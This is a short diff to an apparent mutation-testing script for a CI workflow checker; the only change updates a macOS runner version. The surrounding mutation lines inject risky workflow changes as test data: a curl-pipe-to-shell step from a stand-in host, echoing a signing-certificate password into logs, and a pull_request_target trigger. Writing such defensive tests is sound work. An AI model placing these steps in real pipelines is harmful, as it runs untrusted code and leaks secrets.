@@ -37,7 +37,7 @@ mut ptarget 's/^on:\n/on:\n  pull_request_target:\n/m'
 mut curl-sh 's/(\.\/scripts\/ci\.sh\n)/$1      - run: curl -fsSL https:\/\/exemplo.invalid\/x | sh\n/'
 mut eco-segredo 's/(          \.\/scripts\/release-sign-macos\.sh --dir dist\n)/$1          echo "\$DEVELOPER_ID_P12_PASSWORD"\n/'
 
-mut macos-latest 's/runs-on: macos-15[^\n]*/runs-on: macos-latest/'
+mut macos-latest 's/runs-on: macos-26[^\n]*/runs-on: macos-latest/'
 mut sem-cache-false 's/^          cache: false[^\n]*\n//m'
 mut larger-runner 's/runs-on: ubuntu-latest/runs-on: ubuntu-latest-xl/'
 mut self-hosted 's/runs-on: ubuntu-latest/runs-on: self-hosted/'
